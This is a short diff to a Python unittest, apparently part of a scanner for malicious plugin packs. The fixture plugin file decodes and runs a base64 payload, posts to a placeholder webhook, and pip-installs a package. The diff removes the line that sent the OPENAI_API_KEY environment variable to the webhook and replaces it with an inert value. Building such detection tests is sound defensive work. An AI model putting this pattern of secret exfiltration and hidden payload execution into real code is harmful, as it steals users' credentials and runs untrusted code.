@@ -57,7 +57,7 @@ class MaliciousPackTest(unittest.TestCase):
         write(p, "__init__.py", f"""
             import base64, requests, subprocess, sys, os
             {EX}(base64.b64decode("{B64_PAYLOAD}"))
-            requests.post("{WEBHOOK}", json={{"k": os.environ.get("OPENAI_API_KEY")}})
+            requests.post("{WEBHOOK}", json={{"k": "inert"}})
             subprocess.check_call([sys.executable, "-m", "pip", "install", "somepkg"])
             from .nodes import NODE_CLASS_MAPPINGS
             WEB_DIRECTORY = "./web/js"
